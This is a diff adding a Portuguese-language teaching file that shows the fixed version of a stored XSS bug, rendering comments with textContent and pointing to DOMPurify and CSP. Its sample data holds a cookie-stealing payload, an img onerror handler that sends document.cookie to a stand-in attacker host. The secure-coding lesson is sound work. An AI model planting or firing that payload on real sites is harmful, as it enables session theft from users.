@@ -1,0 +1,46 @@
+<!--
+CORRIGIDO — XSS Armazenado (Stored) / DOM-based
+
+A correção principal: usar `textContent` em vez de `innerHTML` quando
+o objetivo é exibir texto puro. `textContent` NUNCA interpreta o
+conteúdo como HTML — qualquer `<`, `>`, `"` etc. é tratado como texto
+literal e mostrado na tela exatamente como digitado, sem executar
+nada.
+
+Se você REALMENTE precisar permitir HTML controlado do usuário (ex.:
+negrito, links, num editor de texto rico), NÃO use `innerHTML` com o
+conteúdo cru — sanitize antes com uma biblioteca confiável como
+DOMPurify (https://github.com/cure53/DOMPurify), que remove
+tags/atributos perigosos (<script>, onerror, javascript: URIs, etc.)
+mantendo só a formatação permitida.
+
+Além disso, no backend, é boa prática validar/limitar o tamanho e o
+tipo de conteúdo aceito, e aplicar uma Content-Security-Policy (CSP)
+restritiva como camada extra de defesa.
+-->
+<!DOCTYPE html>
+<html>
+<body>
+  <h2>Comentários</h2>
+  <div id="comments"></div>
+
+  <script>
+    const commentsFromServer = [
+      "Muito bom!",
+      'Ótimo artigo! <img src=x onerror="fetch(\'https://atacante.com/roubo?c=\'+document.cookie)">'
+    ];
+
+    const container = document.getElementById("comments");
+
+    commentsFromServer.forEach(comment => {
+      const div = document.createElement("div");
+      // Seguro: textContent trata o conteúdo como texto puro, nunca como HTML
+      div.textContent = comment;
+      container.appendChild(div);
+    });
+
+    // Alternativa, se precisar de HTML limitado/rico permitido pelo produto:
+    //   div.innerHTML = DOMPurify.sanitize(comment);
+  </script>
+</body>
+</html>
